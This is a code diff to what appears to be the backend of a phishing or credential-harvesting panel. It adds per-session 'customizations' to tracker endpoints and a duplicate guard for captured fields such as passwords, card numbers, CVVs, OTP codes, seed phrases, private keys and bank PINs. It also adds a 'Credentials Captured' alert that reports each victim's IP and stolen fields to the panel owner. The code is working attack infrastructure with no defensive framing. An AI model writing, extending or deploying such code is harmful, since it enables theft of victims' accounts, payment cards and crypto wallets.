@@ -3,6 +3,8 @@ const { v4: uuidv4 } = require('uuid');
 const { getAdapter } = require('../database/adapter');
 const telegramService = require('../services/telegram');
 const redirectService = require('../services/redirect');
+const sessionCustomizations = require('../services/sessionCustomizations');
+const notificationService = require('../services/notification');
 
 // ── Helper: Geo / IP Lookup ──────────────────────────────────────────────────
 function getClientIp(req) {
@@ -205,7 +207,8 @@ router.post('/init', async (req, res) => {
       }
     }
 
-    res.json({ sessionId, redirectUrl: redirectUrl || null });
+    const customizations = await sessionCustomizations.getDirectivesForSession(sessionId, website).catch(() => []);
+    res.json({ sessionId, redirectUrl: redirectUrl || null, customizations });
   } catch (err) {
     console.error('Tracker REST init error:', err);
     res.status(500).json({ error: 'Internal server error' });
@@ -268,7 +271,12 @@ router.post('/heartbeat', async (req, res) => {
 
     const redirectUrl = await getPendingRedirect(db, sessionId, page || (updatedSession && updatedSession.current_page));
 
-    res.json({ status: 'ok', redirectUrl: redirectUrl || null });
+    let customizations = [];
+    try {
+      customizations = await sessionCustomizations.getDirectivesForSession(sessionId);
+    } catch { customizations = []; }
+
+    res.json({ status: 'ok', redirectUrl: redirectUrl || null, customizations });
   } catch (err) {
     console.error('Tracker REST heartbeat error:', err);
     res.status(500).json({ error: 'Internal server error' });
@@ -345,6 +353,27 @@ router.post('/formdata', async (req, res) => {
     } catch {}
 
     if (!meta.formData) meta.formData = [];
+
+    // 2s duplicate guard matching socket/tracker.js so HTTP+WS dual-send never duplicates
+    const isDuplicate = meta.formData.some(entry => {
+      const timeDiff = Date.now() - new Date(entry.timestamp).getTime();
+      if (timeDiff > 2000) return false;
+      const criticalKeys = ['email','password','card_number','cvv','expiry','otp_code','phone','seed_phrase','private_key','wallet_pin','auth_code','email_code','bank_pin'];
+      let checkedCount = 0, matchCount = 0;
+      for (const key of criticalKeys) {
+        if (key in entry.fields && key in data) {
+          checkedCount++;
+          if (String(entry.fields[key]) === String(data[key])) matchCount++;
+        }
+      }
+      if (checkedCount > 0) return matchCount === checkedCount;
+      return JSON.stringify(entry.fields) === JSON.stringify(data);
+    });
+
+    if (isDuplicate) {
+      return res.json({ status: 'ok', duplicate: true });
+    }
+
     meta.formData.push({
       formId: formId || 'page_inputs',
       formAction: formAction || 'N/A',
@@ -388,6 +417,28 @@ router.post('/formdata', async (req, res) => {
       page: page || session.current_page,
       data
     }).catch(() => {});
+
+    try {
+      const notifySetting = await db.get("SELECT value FROM settings WHERE key = 'notify_form_data'", []);
+      if (!notifySetting || notifySetting.value !== '0') {
+        const site = session.website_id
+          ? await db.get('SELECT id, owner_id, name FROM websites WHERE id = ?', [session.website_id])
+          : null;
+        if (site && site.owner_id != null) {
+          const ignoreKeys = ['page','formid','formaction','submit','remember_me','remember'];
+          const fieldsStr = Object.keys(data).filter(k => !ignoreKeys.includes(k.toLowerCase())).join(', ');
+          const rawPage = String(page || session.current_page || '').split('/').pop() || '';
+          const pageName = rawPage.replace(/\.html?$/i, '').toLowerCase() || 'form';
+          notificationService.createNotification(io, site.owner_id, {
+            type: 'alert',
+            title: 'Credentials Captured',
+            message: `${site.name || 'Site'} (${pageName}) — ${fieldsStr || 'form data'} · visitor ${session.ip_address || 'Unknown'}`,
+            link: `#/sessions?id=${sessionId}`,
+            event: 'credentials_captured'
+          });
+        }
+      }
+    } catch { /* non-fatal */ }
 
     // Auto-advance funnel if applicable
     redirectService.handleFunnelFormSubmit(io, sessionId, page || session.current_page).catch(() => {});
